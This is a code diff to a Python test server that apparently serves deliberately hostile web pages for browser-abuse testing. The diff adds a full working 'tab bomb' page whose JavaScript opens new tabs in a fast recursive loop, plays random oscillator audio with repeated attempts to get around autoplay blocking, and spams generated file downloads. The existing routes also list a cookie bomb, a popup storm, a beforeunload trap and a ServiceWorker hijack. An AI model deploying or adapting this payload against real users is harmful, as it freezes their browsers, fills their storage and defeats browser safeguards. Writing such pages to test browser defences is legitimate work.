@@ -113,6 +113,7 @@ TESTS = [
     ('/js-popup', 'Popup storm (100 windows)', '⚠️ WARNING: Attempts to open 100 popup windows at random positions. Most browsers block after the first.'),
     ('/js-cookie', 'Cookie bomb (3000 cookies)', '🚨 CRITICAL: Sets 3000 cookies. Future requests to this server include ~12MB of Cookie headers. May DoS the server.'),
     ('/js-beforeunload', 'Unescapable page (beforeunload)', '⚠️ WARNING: Traps you with a beforeunload dialog every time you try to leave. Also opens itself in new tabs.'),
+    ('/js-tabbomb', 'Tab bomb with audio + downloads', '🚨 CRITICAL: Rapidly opens new tabs in a loop. Each tab auto-plays random oscillator audio with visualizer and spams file downloads. Will overwhelm your browser.'),
     ('/js-serviceworker', 'ServiceWorker hijack', '🚨 CRITICAL: Registers a ServiceWorker that intercepts ALL future requests to this origin and injects content.'),
 
     # --- Image/File Abuses ---
@@ -346,6 +347,110 @@ window.onbeforeunload=function(e){e.preventDefault();return e.returnValue='Are y
 setInterval(()=>{document.title='TRAPPED - '+new Date().toLocaleTimeString();},1000);
 let tabCount=0;
 setInterval(()=>{if(tabCount<5){try{window.open(location.href);tabCount++;}catch(e){}}},3000);
+</script></body></html>'''
+
+JS_TABBOMB = b'''<!DOCTYPE html><html><head><title>TAB BOMB ACTIVE</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{background:#0d1117;color:#c9d1d9;font-family:monospace;overflow:hidden}
+h1{color:#f85149;text-align:center;padding:10px;font-size:18px}
+#stats{color:#d29922;text-align:center;font-size:14px;padding:4px}
+canvas{display:block;width:100%;height:calc(100vh - 60px)}
+</style></head><body>
+<h1>TAB BOMB - OSCILLATOR SCOPE + DOWNLOAD SPAM</h1>
+<p id="stats">Tabs: 0 | Downloads: 0 | Oscillators: 0</p>
+<canvas id="scope"></canvas>
+<script>
+// --- Auto-play random oscillator audio with scope visualization ---
+let actx,oscillators=[],analyser,dataArr,canvas,ctx;
+try{
+actx=new(window.AudioContext||window.webkitAudioContext)();
+analyser=actx.createAnalyser();
+analyser.fftSize=2048;
+dataArr=new Uint8Array(analyser.frequencyBinCount);
+let types=['sine','square','sawtooth','triangle'];
+for(let i=0;i<8;i++){
+let o=actx.createOscillator(),g=actx.createGain();
+o.type=types[i%4];
+o.frequency.value=80+Math.random()*12000;
+g.gain.value=0.08;
+o.connect(g);g.connect(analyser);g.connect(actx.destination);
+o.start();
+oscillators.push(o);
+setInterval(()=>{o.frequency.value=80+Math.random()*12000;o.type=types[Math.floor(Math.random()*4)];},30+Math.random()*150);
+}
+}catch(e){}
+
+// Force resume AudioContext (bypass autoplay policy)
+function forceAudio(){if(actx&&actx.state!=='running')actx.resume();requestAnimationFrame(forceAudio);}
+forceAudio();
+// Also try on any user gesture
+['click','touchstart','keydown','mousemove','scroll'].forEach(evt=>{
+document.addEventListener(evt,()=>{if(actx&&actx.state!=='running')actx.resume();},{once:false});
+});
+
+// --- Oscilloscope visualization ---
+canvas=document.getElementById('scope');
+ctx=canvas.getContext('2d');
+function resize(){canvas.width=window.innerWidth;canvas.height=window.innerHeight-60;}
+resize();window.onresize=resize;
+
+let hue=0;
+function drawScope(){
+requestAnimationFrame(drawScope);
+if(!analyser)return;
+analyser.getByteTimeDomainData(dataArr);
+ctx.fillStyle='rgba(13,17,23,0.15)';
+ctx.fillRect(0,0,canvas.width,canvas.height);
+hue=(hue+0.5)%360;
+ctx.lineWidth=2;
+ctx.strokeStyle='hsl('+hue+',100%,60%)';
+ctx.beginPath();
+let sl=canvas.width/dataArr.length;
+for(let i=0;i<dataArr.length;i++){
+let v=dataArr[i]/128.0,y=v*canvas.height/2;
+if(i===0)ctx.moveTo(0,y);else ctx.lineTo(i*sl,y);
+}
+ctx.stroke();
+// second pass with frequency data for extra chaos
+let freqData=new Uint8Array(analyser.frequencyBinCount);
+analyser.getByteFrequencyData(freqData);
+ctx.strokeStyle='hsl('+((hue+180)%360)+',100%,50%)';
+ctx.beginPath();
+for(let i=0;i<freqData.length;i++){
+let y=canvas.height-(freqData[i]/255)*canvas.height;
+if(i===0)ctx.moveTo(0,y);else ctx.lineTo(i*sl,y);
+}
+ctx.stroke();
+}
+drawScope();
+
+// --- Tab bomb: rapidly open new tabs ---
+let tabCount=0,dlCount=0;
+function bombTabs(){
+try{window.open(location.href,'_blank');tabCount++;}catch(e){}
+document.getElementById('stats').textContent='Tabs: '+tabCount+' | Downloads: '+dlCount+' | Oscillators: '+oscillators.length;
+setTimeout(bombTabs,50+Math.floor(Math.random()*200));
+}
+setTimeout(bombTabs,300);
+
+// --- Download spam loop ---
+function spamDownloads(){
+for(let i=0;i<5;i++){
+try{
+let a=document.createElement('a');
+a.href=URL.createObjectURL(new Blob([Math.random().toString(36).repeat(500)]));
+a.download='bomb_'+Date.now()+'_'+Math.floor(Math.random()*99999)+'.txt';
+document.body.appendChild(a);a.click();document.body.removeChild(a);
+dlCount++;
+}catch(e){}
+}
+document.getElementById('stats').textContent='Tabs: '+tabCount+' | Downloads: '+dlCount+' | Oscillators: '+oscillators.length;
+setTimeout(spamDownloads,200+Math.floor(Math.random()*500));
+}
+setTimeout(spamDownloads,500);
+
+document.title='TAB BOMB #'+Math.floor(Math.random()*99999);
 </script></body></html>'''
 
 JS_SERVICEWORKER = '''<!DOCTYPE html><html><head><title>ServiceWorker hijack</title></head><body>
@@ -657,6 +762,7 @@ class Handler(http.server.BaseHTTPRequestHandler):
         elif p == '/js-popup':        self._r(200, {'Content-Type': 'text/html'}, JS_POPUP)
         elif p == '/js-cookie':       self._r(200, {'Content-Type': 'text/html'}, JS_COOKIE)
         elif p == '/js-beforeunload': self._r(200, {'Content-Type': 'text/html'}, JS_BEFOREUNLOAD)
+        elif p == '/js-tabbomb':     self._r(200, {'Content-Type': 'text/html'}, JS_TABBOMB)
         elif p == '/js-serviceworker':self._r(200, {'Content-Type': 'text/html'}, JS_SERVICEWORKER)
         # --- Image/File abuses ---
         elif p == '/img-bait':
